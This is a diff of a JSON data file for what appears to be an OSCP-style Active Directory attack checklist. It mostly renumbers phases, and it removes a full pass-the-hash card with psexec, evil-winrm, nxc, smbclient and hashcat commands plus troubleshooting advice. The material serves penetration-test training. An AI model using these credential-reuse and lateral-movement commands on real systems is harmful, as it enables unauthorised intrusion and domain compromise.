-  "phase": "AD Set: 5 Spray & Paths",
+  "phase": "AD Set: 6 Spray & Paths",
   "title": "AS-REP Roasting",
   "description": "Accounts with Kerberos pre-auth disabled can be attacked without credentials. Request AS-REP tickets and crack offline.",
   "commands": [
@@ -21563,124 +21688,8 @@
   "seeAlso": null
  },
  {
-  "id": "v3-ad-6",
-  "phase": "AD Set: 5 Spray & Paths",
-  "title": "Pass-the-hash & hash cracking",
-  "description": "NTLM hashes don't need cracking — pass them directly. If you do crack, use hashcat with rules.",
-  "commands": [
-   {
-    "cmd": "impacket-psexec -hashes 00000000000000000000000000000000:'<NTHASH>' Administrator@$IP",
-    "explanation": "The course form, with the LM half written out as zeros. A bare colon works too; both mean an empty LM half"
-   },
-   {
-    "cmd": "evil-winrm -i $IP -u user -H '<NTLM_HASH>'",
-    "explanation": "WinRM shell with the hash, in the user's own context rather than SYSTEM",
-    "note": "Needs 5985 open and the account in Remote Management Users or the local Administrators group."
-   },
-   {
-    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local",
-    "explanation": "For a DOMAIN account hash. Using this form with a local account fails as though the hash were wrong, which is the usual confusion on this card"
-   },
-   {
-    "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
-    "explanation": "Crack the NT hash instead of passing it",
-    "note": "A different workflow. Mode 1000 is NTLM. You do not need the plaintext to authenticate - crack only when you need the password itself, for a web login, a service, or reuse outside the domain."
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – AD Methodology",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
-   },
-   {
-    "label": "The Hacker Recipes",
-    "url": "https://www.thehacker.recipes/ad/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "Impacket",
-    "url": "https://github.com/fortra/impacket"
-   },
-   {
-    "label": "NetExec",
-    "url": "https://github.com/Pennyw0rth/NetExec"
-   },
-   {
-    "label": "hashcat",
-    "url": "https://github.com/hashcat/hashcat"
-   },
-   {
-    "label": "evil-winrm",
-    "url": "https://github.com/Hackplayers/evil-winrm"
-   }
-  ],
-  "guides": [
-   {
-    "label": "OSCP Notes: AD & Pivoting",
-    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-active-directory-and-pivoting-cheat-sheet-af42c46fd67b"
-   },
-   {
-    "label": "Lateral Movement: Pass the Hash",
-    "url": "https://www.hackingarticles.in/lateral-movement-pass-the-hash-attack/"
-   }
-  ],
-  "kind": "check",
-  "objective": "Establish whether an NT hash you hold authenticates as that user, and on which host, without cracking it first.",
-  "env": "kali",
-  "prereqs": [
-   {
-    "text": "A 32-hex NT hash from a SAM, LSA or registry dump",
-    "need": "cred"
-   },
-   {
-    "text": "A chosen target host. Every command here is host-specific, which is why they use $IP and not $DC_IP",
-    "need": "target"
-   }
-  ],
-  "expected": "nxc prints a plus marker with the domain and account for a hash that authenticates, and appends (Pwn3d!) where that account is a local admin. A rejected hash gives STATUS_LOGON_FAILURE immediately.",
-  "interpretation": "Only the NT half is usable. Where a tool wants the full LM:NT pair, the LM field is padding, so the empty value before the colon is correct rather than a typo. This is NTLM authentication, so it fails wherever NTLM is disabled or only Kerberos is accepted, and the symptom is an immediate rejection of a hash you know is good. The most common mix-up on this card is hash type: a 32-hex NT hash can be passed, while anything shaped like user::DOMAIN:challenge:response captured from Responder is an NTLMv2 response and can only be cracked or relayed - it will never pass. Set the hash as the active credential in Loot rather than pasting it into the command: the substitution engine converts -p to -H for nxc and to -hashes :NT for impacket, which is what the LM:NT padding question is really about. Account scope is the second trap: a local account's hash must be used with local authentication, and passing it with -d domain.local fails as though the hash were wrong. Access level differs by tool, so choose deliberately: psexec needs local admin because it writes to ADMIN$ and creates a service, and gives you SYSTEM; evil-winrm gives the user's own context and will work for a non-admin in the right group. If nxc validates the hash but psexec fails, suspect AV on the dropped service binary rather than authentication, and try another execution method on the lateral-movement card.\n\nTwo limits worth knowing before you spend time here. Pass-the-hash is NTLM only - a Kerberos-only path will refuse it, which is one reason an attack that works by hostname fails by IP. And a local account that is not RID 500 is filtered by UAC remote restrictions, so a correct hash for a local admin that is not THE Administrator can still be denied over the network. That is a configuration answer, not a wrong hash.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Hash authenticates and you have a shell - record the access level and keep the hash in Loot. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "Hash tested against every host in scope and refused everywhere - that account is not useful here; keep the hash in case you reach a host where it is."
-   },
-   {
-    "set": "review",
-    "when": "Hash validates but every execution method fails - likely AV or no admin rights on this host; try another method or a host where it shows (Pwn3d!)."
-   },
-   {
-    "set": "blocked",
-    "when": "NTLM refused outright, or what you hold is an NTLMv2 response rather than an NT hash - crack or relay it instead."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "nxc smb $IP -u user -p 'password' --local-auth",
-    "explanation": "For a hash out of a SAM dump — a LOCAL account. Set the hash as your active credential in Loot and the engine turns -p into -H for you"
-   },
-   {
-    "cmd": "impacket-psexec domain.local/user:password@$IP",
-    "explanation": "SYSTEM shell with the hash. With a hash-type credential active the engine rewrites this to -hashes :NT automatically"
-   },
-   {
-    "cmd": "smbclient \\\\\\\\\\\\\\\\$IP\\\\\\\\<SHARE> -U Administrator --pw-nt-hash '<NTHASH>'",
-    "explanation": "smbclient takes the hash directly - no cracking, no impacket, when all you want is the share"
-   }
-  ],
-  "conditional": {
-   "when": "you hold an NT hash rather than a password - passing it and cracking it are different workflows, and this card is the first one"
-  },
-  "priority": 4,
-  "seeAlso": null
- },
- {
   "id": "v3-ad-6a",
-  "phase": "AD Set: 5 Spray & Paths",
+  "phase": "AD Set: 6 Spray & Paths",
   "title": "NTLM relay attacks",
   "description": "If SMB signing is disabled (common on non-DC machines), relay captured NTLM authentication to other hosts.",
   "commands": [
@@ -21796,7 +21805,7 @@
  },
  {
   "id": "v3-ad-10",
-  "phase": "AD Set: 5 Spray & Paths",
+  "phase": "AD Set: 6 Spray & Paths",
   "title": "ACL abuse (GenericAll, GenericWrite, WriteDACL)",
   "description": "BloodHound reveals ACL misconfigs. GenericAll on a user = reset their password. On a group = add yourself. WriteDACL = grant yourself any permissions.",
   "commands": [
@@ -21916,7 +21925,7 @@
  },
  {
   "id": "v3-adx-11",
-  "phase": "AD Set: 5 Spray & Paths",
+  "phase": "AD Set: 6 Spray & Paths",
   "title": "ForceChangePassword abuse",
   "description": "If BloodHound shows a ForceChangePassword edge from your user to a target, you can reset their password without knowing the current one. Immediate lateral movement.",
   "commands": [
@@ -22017,7 +22026,7 @@
  },
  {
   "id": "v3-adx-1",
-  "phase": "AD Set: 5 Spray & Paths",
+  "phase": "AD Set: 6 Spray & Paths",
   "title": "GPO abuse for domain escalation",
   "description": "If you have GenericAll, GenericWrite, or WriteProperty on a GPO linked to a target OU, you can push a scheduled task, startup script, or user rights assignment to compromise machines in that OU.",
   "commands": [
@@ -22119,7 +22128,7 @@
  },
  {
   "id": "v3-ad-11",
-  "phase": "AD Set: 5 Spray & Paths",
+  "phase": "AD Set: 6 Spray & Paths",
   "title": "Constrained & unconstrained delegation",
   "description": "Delegation allows services to impersonate users. Constrained = impersonate any user to specific services. Unconstrained = stores TGTs in memory.",
   "commands": [
@@ -22226,7 +22235,7 @@
  },
  {
   "id": "v3-ad-15c",
-  "phase": "AD Set: 5 Spray & Paths",
+  "phase": "AD Set: 6 Spray & Paths",
   "title": "Resource-Based Constrained Delegation (RBCD)",
   "description": "If you can write to a computer's msDS-AllowedToActOnBehalfOfOtherIdentity, create a machine account and impersonate any user to that computer.",
   "commands": [
@@ -22335,7 +22344,7 @@
  },
  {
   "id": "v3-ad-13",
-  "phase": "AD Set: 5 Spray & Paths",
+  "phase": "AD Set: 6 Spray & Paths",
   "title": "Shadow Credentials",
   "description": "If you have GenericWrite on a computer or user, add shadow credentials (msDS-KeyCredentialLink) to authenticate as that account.",
   "commands": [
@@ -22437,7 +22446,7 @@
  },
  {
   "id": "v3-ad-15b",
-  "phase": "AD Set: 5 Spray & Paths",
+  "phase": "AD Set: 6 Spray & Paths",
   "title": "LAPS password reading",
   "description": "LAPS stores local admin passwords in AD. If you have read permissions on the LAPS attributes, you get cleartext local admin passwords.",
   "commands": [
@@ -22528,7 +22537,7 @@
  },
  {
   "id": "v3-ad-15a",
-  "phase": "AD Set: 5 Spray & Paths",
+  "phase": "AD Set: 6 Spray & Paths",
   "title": "GPP / cPassword (Group Policy Preferences)",
   "description": "Old GPP stored encrypted passwords in SYSVOL readable by all domain users. Microsoft published the AES key — any domain user can decrypt them.",
   "commands": [
@@ -22615,7 +22624,7 @@
  },
  {
   "id": "v3-adx-0",
-  "phase": "AD Set: 5 Spray & Paths",
+  "phase": "AD Set: 6 Spray & Paths",
   "title": "Overpass-the-hash / pass-the-key",
   "description": "Convert an NTLM hash into a Kerberos TGT, then use Kerberos authentication. Useful when NTLM auth is blocked but Kerberos works, or to avoid detection.",
   "commands": [
@@ -22716,7 +22725,7 @@
  },
  {
   "id": "v3-ad-7",
-  "phase": "AD Set: 6 Move to next host",
+  "phase": "AD Set: 8 Move to next host",
   "title": "PsExec / WMI / WinRM",
   "description": "With credentials or hashes, move to other domain machines. PsExec = SYSTEM shell, WMI = stealthier, WinRM = cleanest. Try all three.",
   "commands": [
@@ -22867,7 +22876,7 @@
  },
  {
   "id": "v3-ad-9a",
-  "phase": "AD Set: 6 Move to next host",
+  "phase": "AD Set: 8 Move to next host",
   "title": "RDP for lateral movement",
   "description": "Sometimes you need a GUI session for running local tools, browsing files, or exploiting a GUI-only application.",
   "commands": [
@@ -22959,7 +22968,7 @@
  },
  {
   "id": "v4-ad-15-move",
-  "phase": "AD Set: 6 Move to next host",
+  "phase": "AD Set: 8 Move to next host",
   "env": "kali",
   "kind": "check",
   "title": "Move to the next host, and repeat",
@@ -23020,7 +23029,7 @@
  },
  {
   "id": "v4-ad-takeover",
-  "phase": "AD Set: 7 Domain Takeover",
+  "phase": "AD Set: 9 Domain Takeover",
   "priority": 1,
   "kind": "check",
   "env": "either",
@@ -23118,7 +23127,7 @@
  },
  {
   "id": "v3-ad-14",
-  "phase": "AD Set: 7 Domain Takeover",
+  "phase": "AD Set: 9 Domain Takeover",
   "title": "DCSync — dump all domain hashes",
   "description": "With DA, Enterprise Admin, or DS-Replication-Get-Changes-All, you can DCSync to extract every account's NTLM hash from the DC.",
   "commands": [
@@ -23221,7 +23230,7 @@
  },
  {
   "id": "v3-ad-15",
-  "phase": "AD Set: 7 Domain Takeover",
+  "phase": "AD Set: 9 Domain Takeover",
   "title": "Golden & Silver Tickets",
   "description": "Golden ticket = forge any TGT using krbtgt hash (full domain access). Silver ticket = forge TGS for specific service. Useful for persistence if you lose access.",
   "commands": [
@@ -23330,7 +23339,7 @@
  },
  {
   "id": "v3-ad-16",
-  "phase": "AD Set: 7 Domain Takeover",
+  "phase": "AD Set: 9 Domain Takeover",
   "title": "AD set proof capture — ALL machines",
   "description": "You need proof from EACH machine in the AD set, not just the DC. Go back and capture proof from intermediate hosts too.",
   "commands": [
